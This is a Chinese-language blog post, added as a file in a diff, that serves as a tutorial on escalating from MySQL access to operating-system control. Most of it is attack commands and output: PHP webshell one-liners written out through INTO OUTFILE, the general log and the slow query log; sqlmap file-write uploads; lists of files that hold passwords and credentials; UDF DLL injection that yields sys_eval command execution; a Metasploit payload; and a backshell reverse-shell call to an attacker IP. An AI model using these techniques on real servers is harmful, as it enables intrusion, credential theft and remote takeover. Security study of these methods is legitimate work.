@@ -1,0 +1,131 @@
+{
+  "title": "MySQL提权",
+  "date": "2025-07-22T22:02:40+08:00",
+  "lastmod": "2025-07-22T22:02:57+08:00",
+  "draft": false,
+  "url": "/2025/07/22/mysql提权/",
+  "wordpress_id": 561,
+  "wordpress_source": "https://sun1028.top/2025/07/22/mysql%e6%8f%90%e6%9d%83/",
+  "description": "有师傅问到我相关的问题，我也正好来研究一下 首先了解一下 MySQL数据库提权思路 检测数据库存在，探测端口  […]",
+  "categories": [
+    "Web"
+  ],
+  "tags": []
+}
+
+<p class="wp-block-paragraph">有师傅问到我相关的问题，我也正好来研究一下</p>
+<p class="wp-block-paragraph">首先了解一下</p>
+<h2 class="wp-block-heading">MySQL数据库提权思路</h2>
+<ul class="wp-block-list">
+<li>检测数据库存在，探测端口</li>
+<li>获得数据库的权限密码</li>
+<li>查看数据库类型</li>
+</ul>
+<p class="wp-block-paragraph">其中获取密码是账号密码是关键</p>
+<p class="wp-block-paragraph">其中拿到权限的方法基本就这几种</p>
+<ul class="wp-block-list">
+<li>3306弱口令爆破</li>
+<li>sqlmap的-sql-shell模式</li>
+<li>网站的数据库配置文件</li>
+<li>1day漏洞获取权限</li>
+</ul>
+<p class="wp-block-paragraph">在我自己的理解就是，利用数据库去提权到服务器</p>
+<p class="wp-block-paragraph">简单来说，就是得先有数据库的访问权限才可以，然后通过各种方法提权至操作系统</p>
+<h2 class="wp-block-heading">Webshell权限</h2>
+<pre class="wp-block-preformatted">知道网站的物理路径并且有该路径写入权限<br/>高权限数据库用户<br/>secure_file_priv无限制load_file ()可用</pre>
+<p class="wp-block-paragraph">可以用基础的查询语句看是否有限制</p>
+<pre class="wp-block-preformatted">show variables like "secure_file_priv";</pre>
+<pre class="wp-block-preformatted">mysql&gt; show variables like "secure_file_priv";<br/>+------------------+-------+<br/>| Variable_name    | Value |<br/>+------------------+-------+<br/>| secure_file_priv |       |<br/>+------------------+-------+<br/>1 row in set, 1 warning (0.01 sec)</pre>
+<figure class="wp-block-table"><table class="has-fixed-layout"><thead><tr><th>value</th><th>说明</th></tr></thead><tbody><tr><td>NULL</td><td>不允许导入或导出</td></tr><tr><td>/tmp</td><td>只允许在 /tmp 目录导入导出</td></tr><tr><td>空</td><td>不限制导出的目录</td></tr></tbody></table></figure>
+<p class="wp-block-paragraph">其中对MySQL版本中，5.5之前的配置默认是空的，所以可以向任意路径写入文件</p>
+<p class="wp-block-paragraph">在5.5以后配置默认是NULL，这就没办法写入文件</p>
+<p class="wp-block-paragraph">如果满足上面的条件，就可以利用SQL语句写入shell</p>
+<h3 class="wp-block-heading">通过into outfile写入文件</h3>
+<p class="wp-block-paragraph">以写入phpinfo为例</p>
+<pre class="wp-block-preformatted">select '&lt;?php phpinfo(); ?&gt;' into outfile '/var/www/html/info.php';</pre>
+<p class="wp-block-paragraph">或者实际中</p>
+<pre class="wp-block-preformatted">Select '&lt;?php eval($_POST[cmd])?&gt;' into outfile '物理路径';<br/>and 1=2 union all select 一句话HEX值 into outfile '路径';</pre>
+<p class="wp-block-paragraph">也可以通过创建表进行</p>
+<pre class="wp-block-preformatted">CREATE TABLE `mysql`.`darkmoon` (`darkmoon1` TEXT NOT NULL );<br/>INSERT INTO `mysql`.`darkmoon` (`darkmoon1` ) VALUES ('&lt;?php @eval($_POST[pass]);?&gt;');<br/>SELECT `darkmoon1` FROM `darkmoon` INTO OUTFILE 'd://Wh0ale.php';<br/>DROP TABLE IF EXISTS `darkmoon`;</pre>
+<p class="wp-block-paragraph">sqlmap的操作</p>
+<pre class="wp-block-preformatted">sqlmap -u "http://x.x.x.x/?id=x" --file-write="/path/to/shell.php" --file-dest="/var/www/html/test/shell.php"</pre>
+<p class="wp-block-paragraph">研究MySQL可以使用Navicat Premium去研究</p>
+<figure class="wp-block-image size-large"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/07/image-20250411202052461-1024x684.png"><img alt="" class="wp-image-562" data-original="/wp-content/uploads/2025/07/image-20250411202052461-1024x684.png" decoding="async" height="684" loading="lazy" sizes="auto, (max-width: 1024px) 100vw, 1024px" src="/wp-content/uploads/2025/07/image-20250411202052461-1024x684.png" width="1024"/></div></figure>
+<p class="wp-block-paragraph">在一般情况下Linux系统下分配比较严格</p>
+<p class="wp-block-paragraph">一些常用的系统配置文件</p>
+<p class="wp-block-paragraph">Windows下的</p>
+<pre class="wp-block-preformatted">1. c:/boot.ini //查看系统版本<br/>2. c:/windows/php.ini //php配置信息<br/>3. c:/windows/my.ini //MYSQL配置文件，记录管理员登陆过的MYSQL用户名和密码<br/>4. c:/winnt/php.ini<br/>5. c:/winnt/my.ini<br/>6. c:\mysql\data\mysql\user.MYD //存储了mysql.user表中的数据库连接密码<br/>7. c:\Program Files\RhinoSoft.com\Serv-U\ServUDaemon.ini //存储了虚拟主机网站路径和密码<br/>8. c:\Program Files\Serv-U\ServUDaemon.ini<br/>9. c:\windows\system32\inetsrv\MetaBase.xml 查看IIS的虚拟主机配置<br/>10. c:\windows\repair\sam //存储了WINDOWS系统初次安装的密码<br/>11. c:\Program Files\ Serv-U\ServUAdmin.exe //6.0版本以前的serv-u管理员密码存储于此<br/>12. c:\Program Files\RhinoSoft.com\ServUDaemon.exe<br/>13. C:\Documents and Settings\All Users\Application Data\Symantec\pcAnywhere\*.cif文件<br/>14. //存储了pcAnywhere的登陆密码<br/>15. c:\Program Files\Apache Group\Apache\conf\httpd.conf 或C:\apache\conf\httpd.conf //查看WINDOWS系统apache文件<br/>16. c:/Resin-3.0.14/conf/resin.conf //查看jsp开发的网站 resin文件配置信息.<br/>17. c:/Resin/conf/resin.conf /usr/local/resin/conf/resin.conf 查看linux系统配置的JSP虚拟主机<br/>18. d:\APACHE\Apache2\conf\httpd.conf<br/>19. C:\Program Files\mysql\my.ini<br/>20. C:\mysql\data\mysql\user.MYD 存在MYSQL系统中的用户密码</pre>
+<p class="wp-block-paragraph">Linux/Unix下的</p>
+<pre class="wp-block-preformatted">1. /usr/local/app/apache2/conf/httpd.conf //apache2缺省配置文件<br/>2. /usr/local/apache2/conf/httpd.conf<br/>3. /usr/local/app/apache2/conf/extra/httpd-vhosts.conf //虚拟网站设置<br/>4. /usr/local/app/php5/lib/php.ini //PHP相关设置<br/>5. /etc/sysconfig/iptables //从中得到防火墙规则策略<br/>6. /etc/httpd/conf/httpd.conf // apache配置文件<br/>7. /etc/rsyncd.conf //同步程序配置文件<br/>8. /etc/my.cnf //mysql的配置文件<br/>9. /etc/redhat-release //系统版本<br/>10. /etc/issue<br/>11. /etc/issue.net<br/>12. /usr/local/app/php5/lib/php.ini //PHP相关设置<br/>13. /usr/local/app/apache2/conf/extra/httpd-vhosts.conf //虚拟网站设置<br/>14. /etc/httpd/conf/httpd.conf或/usr/local/apche/conf/httpd.conf 查看linux APACHE虚拟主机配置文件<br/>15. /usr/local/resin-3.0.22/conf/resin.conf 针对3.0.22的RESIN配置文件查看<br/>16. /usr/local/resin-pro-3.0.22/conf/resin.conf 同上<br/>17. /usr/local/app/apache2/conf/extra/httpd-vhosts.conf APASHE虚拟主机查看<br/>18. /etc/httpd/conf/httpd.conf或/usr/local/apche/conf /httpd.conf 查看linux APACHE虚拟主机配置文件<br/>19. /usr/local/resin-3.0.22/conf/resin.conf 针对3.0.22的RESIN配置文件查看<br/>20. /usr/local/resin-pro-3.0.22/conf/resin.conf 同上<br/>21. /usr/local/app/apache2/conf/extra/httpd-vhosts.conf APASHE虚拟主机查看<br/>22. /etc/sysconfig/iptables 查看防火墙策略<br/>23. load_file(char(47)) 可以列出FreeBSD,Sunos系统根目录<br/>24. replace(load_file(0×2F6574632F706173737764),0×3c,0×20)<br/>25. replace(load_file(char(47,101,116,99,47,112,97,115,115,119,100)),char(60),char(32))</pre>
+<h3 class="wp-block-heading">通过terminated by写入文件</h3>
+<pre class="wp-block-preformatted">?id=1 limit 1 into outfile 'C:/wamp64/www/work/webshell.php' lines terminated by '&lt;?php phpinfo() ?&gt;';</pre>
+<h3 class="wp-block-heading">通过general log写文件</h3>
+<p class="wp-block-paragraph">因为MySQL 5.0以上版本会创建日志文件，可以通过修改日志文件的全局变量来getshell</p>
+<p class="wp-block-paragraph">可以通过语句查询，general_log，一般是默认关闭的，开启后可记录用户输入的每条指令，会把其保存到对应的日志文件中</p>
+<pre class="wp-block-preformatted">mysql&gt; show variables like 'general%';<br/>+------------------+--------------------------------------------------------------------------+<br/>| Variable_name    | Value                                                                    |<br/>+------------------+--------------------------------------------------------------------------+<br/>| general_log      | OFF                                                                      |<br/>| general_log_file | D:\phpstudy\phpstudy_pro\Extensions\MySQL5.7.26\data\LAPTOP-CC5EB5VC.log |<br/>+------------------+--------------------------------------------------------------------------+<br/>2 rows in set, 1 warning (0.01 sec)</pre>
+<p class="wp-block-paragraph">可以通过feneral_log存储位置改为web目录，同时向日志文件写入内容</p>
+<pre class="wp-block-preformatted"># 更改日志文件位置<br/>set global general_log = "ON";<br/>set global general_log_file='/var/www/html/info.php';<br/>​<br/># 查看当前配置<br/>mysql&gt; SHOW VARIABLES LIKE 'general%';<br/>+------------------+-----------------------------+<br/>| Variable_name    | Value                       |<br/>+------------------+-----------------------------+<br/>| general_log      | ON                          |<br/>| general_log_file | /var/www/html/shell.php     |<br/>+------------------+-----------------------------+<br/>​<br/># 往日志里面写入 payload<br/>select '&lt;?php phpinfo();?&gt;';<br/>​</pre>
+<p class="wp-block-paragraph">写入成功了，但是文件是由MySQL创建的，其他用户没有权限的</p>
+<p class="wp-block-paragraph">当我们去访问时会出现500状态码，Linux 系统这种情况基本上不会成功，只有在 Windows 系统下成功率会高一些，我们对此文件没有read权限</p>
+<h3 class="wp-block-heading">慢查询写入shell</h3>
+<p class="wp-block-paragraph">就是利用数据库的慢查询日志功能，通过漏洞或配置问题，执行恶意命令（写入shell）控制服务器</p>
+<p class="wp-block-paragraph">那么什么叫慢查询日志呢？</p>
+<p class="wp-block-paragraph">在MySQL等数据库中呢，慢查询日志是一个记录执行时间超过指定阙值的查询的日志文件，作用是帮助管理员分析哪些查询语句执行的比较慢，从而进行优化</p>
+<p class="wp-block-paragraph">一般都是通过long_query_time选项来设置这个时间值，时间以秒为单位，可精确到微秒</p>
+<pre class="wp-block-preformatted">mysql&gt; show global variables like '%long_query_time%';<br/>ERROR 2006 (HY000): MySQL server has gone away<br/>No connection. Trying to reconnect...<br/>Connection id:    11<br/>Current database: *** NONE ***<br/>​<br/>+-----------------+-----------+<br/>| Variable_name   | Value     |<br/>+-----------------+-----------+<br/>| long_query_time | 10.000000 |<br/>+-----------------+-----------+<br/>1 row in set, 1 warning (0.01 sec)</pre>
+<p class="wp-block-paragraph">一般执行sql语句是执行时间不会超过10s的，默认是禁用状态</p>
+<pre class="wp-block-preformatted"># 开启慢查询日志<br/>set global slow_query_log="ON";<br/># 设置慢查询的日志路径<br/>set global slow_query_log_file="/var/www/html/x1ong.php";<br/># 当一个查询超过long_query_time所定义的值的时候，会将该查询记录到日志中<br/>mysql&gt; select '&lt;?php phpinfo();?&gt;' or sleep(10);<br/>+-----------------------------------+<br/>| '&lt;?php phpinfo();?&gt;' or sleep(10) |<br/>+-----------------------------------+<br/>|                                 0 |<br/>+-----------------------------------+<br/>1 row in set, 1 warning (10.00 sec)<br/>​<br/># /var/www/html/x1ong.php 慢查询日志文件中的内容: <br/>/usr/sbin/mysqld, Version: 5.7.38 (MySQL Community Server (GPL)). started with:<br/>Tcp port: 3306  Unix socket: /var/lib/mysql/mysql.sock<br/>Time                 Id Command    Argument<br/># Time: 2023-07-25T02:26:26.779972Z<br/># User@Host: root[root] @ localhost []  Id:     3<br/># Query_time: 10.000190  Lock_time: 0.000000 Rows_sent: 1  Rows_examined: 0<br/>SET timestamp=1690251986;<br/>select '&lt;?php phpinfo();?&gt;' or sleep(10);</pre>
+<p class="wp-block-paragraph">写入成功了，但仍然文件是由MySQL创建的，我们是不能去访问的，但是可以用webshell工具了就</p>
+<h3 class="wp-block-heading">Hash破解</h3>
+<p class="wp-block-paragraph">这种就假设SQL注入存在DBA提权（即数据库管理员，超级权限用户）同时我们对3306端口可访问的通，就可以通过提取MySQL的hash来解密</p>
+<p class="wp-block-paragraph">对MySQL版本有要求，要求MySQL版本 &lt;= 5.6 （基本比较少见了）</p>
+<h2 class="wp-block-heading">UDF提权</h2>
+<pre class="wp-block-preformatted">UDF -- user defined function - 自定义函数，数据库功能的扩展，用户可以通过自定义函数可实现在MySQL中无法方便实现的功能，其添加的新函数都可以在SQL语句中调用，就像调用本机函数version()一样，但是对MySQL版本仍然有限制，紧使用于MySQL 5.5.9以下版本</pre>
+<h3 class="wp-block-heading">动态链接库</h3>
+<p class="wp-block-paragraph">如果是MySQL &gt;= 5.1版本，必须把UDF的动态链接库文件放置于MySQL安装目录下的lib/plugin文件夹下才能创建自定义函数</p>
+<p class="wp-block-paragraph">sqlmap中的动态链接文件</p>
+<pre class="wp-block-preformatted">/path/to/sqlmap/data/udf/mysql</pre>
+<p class="wp-block-paragraph">其中sqlmap自带的动态链接库为了防止被误杀都经过了编码处理，不能被直接使用，都是需要他自带的脚本进行解码后使用的（cloak.py）</p>
+<p class="wp-block-paragraph">msf中的动态链接库文件</p>
+<pre class="wp-block-preformatted">/path/to/msf/embedded/framework/data/exploits/mysql</pre>
+<h3 class="wp-block-heading">插入目录存放位置</h3>
+<pre class="wp-block-preformatted">show variables like '%plugin%';</pre>
+<h3 class="wp-block-heading">写入动态链接库</h3>
+<p class="wp-block-paragraph">SQL注入且最高权限，plugin目录可以写且需要secure_file_priv无限制，MySQL插件目录可以被MySQL用户写入，可以通过sqlmap来上传动态链接库，又因为GET有字节长度限制，所以常通过POST注入才可以执行攻击</p>
+<pre class="wp-block-preformatted">sqlmap -u "http://172.20.10.5/sql/Less-1/" --data="id=1" \<br/>--file-write="/Users/x1ong/Downloads/lib_mysqludf_sys_32.dll" \           <br/>--file-dest="C:/phpStudy/PHPTutorial/MySQL/lib/plugin/udf.dll" </pre>
+<h3 class="wp-block-heading">执行sql语句</h3>
+<p class="wp-block-paragraph">将动态链接库文件先在本地进行十六进制编码，接着将编码的内容导出至 <code>udf.txt</code> 文件中（需要有 <code>secure_file_priv</code> 权限）</p>
+<pre class="wp-block-preformatted">mysql&gt; select hex(load_file('C:\lib_mysqludf_sys_32.dll')) into dumpfile C:\udf.txt";<br/>Query OK, 1 row affected (0.00 sec)</pre>
+<p class="wp-block-paragraph">其中这里必须使用dumpfike，由于outfile导出的末行有换行符，导致内容跟原文件内容存在差异，这一步得到<code>lib_mysqludf_sys_32.dll</code> 文件的十六进制内容</p>
+<p class="wp-block-paragraph">可利用MySQL自带的hex函数来编码</p>
+<pre class="wp-block-preformatted">selext 0x4D5A90000300000004000000FFFF..... into dumpfile "C:/phpStudy/PHPTutorial/MySQL/lib/plugin/udf.dll"</pre>
+<p class="wp-block-paragraph">执行sql命令写入dll文件可使用load_file()函数查看该文件</p>
+<h3 class="wp-block-heading">创建自定义函数</h3>
+<pre class="wp-block-preformatted">mysql&gt; select * from mysql.func;<br/>Empty set (0.00 sec)</pre>
+<p class="wp-block-paragraph">命令执行即可</p>
+<pre class="wp-block-preformatted">CREATE FUNCTION sys_eval RETURNS STRING SONAME 'udf.dll';<br/>select sys_eval('whoami');<br/>​<br/>mysql&gt; select sys_eval("whoami");<br/>+-------------------------------+<br/>| sys_eval("whoami")            |<br/>+-------------------------------+<br/>| win-ehv7hmk07c1\administrator |<br/>+-------------------------------+<br/>1 row in set (0.06 sec)</pre>
+<h3 class="wp-block-heading">删除函数</h3>
+<pre class="wp-block-preformatted">mysql &gt; drop function sys_eval;</pre>
+<h3 class="wp-block-heading">msf相关模块的利用</h3>
+<p class="wp-block-paragraph">利用条件是mysql运行远程登陆</p>
+<pre class="wp-block-preformatted">msf6 &gt; set payload linux/x86/shell/bind_tcp</pre>
+<h3 class="wp-block-heading">UDF shell</h3>
+<p class="wp-block-paragraph">假设目标 MySQL 在内网情况下，无法直连 MySQL 或者 MySQL 不允许外连，这个时候一些网页脚本就比较方便好用了</p>
+<p class="wp-block-paragraph">UDF 命令执行大马：<a href="https://github.com/echohun/tools/blob/master/%E5%A4%A7%E9%A9%AC/udf.php">https://github.com/echohun/tools/blob/master/大马/udf.php</a></p>
+<h2 class="wp-block-heading">反弹shell提权</h2>
+<pre class="wp-block-preformatted">cmdshell        # 执行cmd<br/>downloader      # 下载者,到网上下载指定文件并保存到指定目录<br/>open3389        # 通用开3389终端服务,可指定端口(不改端口无需重启)<br/>backshell       # 反弹Shell<br/>ProcessView     # 枚举系统进程<br/>KillProcess     # 终止指定进程<br/>regread         # 读注册表<br/>regwrite        # 写注册表<br/>shut            # 关机,注销,重启<br/>about           # 说明与帮助函数</pre>
+<p class="wp-block-paragraph">相比其他方法这个有些老了</p>
+<p class="wp-block-paragraph">也是利用动态链接库</p>
+<p class="wp-block-paragraph">这里有两个</p>
+<figure class="wp-block-embed"><div class="wp-block-embed__wrapper">
+https://github.com/Geekby/langouster_udf
+</div></figure>
+<figure class="wp-block-embed"><div class="wp-block-embed__wrapper">
+https://x1ong.lanzouq.com/iGD2A13ht84d
+</div></figure>
+<p class="wp-block-paragraph">在攻击机上开启监听，然后再在目标机上导入dll动态链接库创建自定义函数</p>
+<pre class="wp-block-preformatted">CREATE FUNCTION backshell RETURNS STRING SONAME 'udf.dll';</pre>
+<p class="wp-block-paragraph">进行反弹shell</p>
+<pre class="wp-block-preformatted">select backshell("IP", 2333);</pre>
+<p class="wp-block-paragraph">持续更新~~~</p>
+
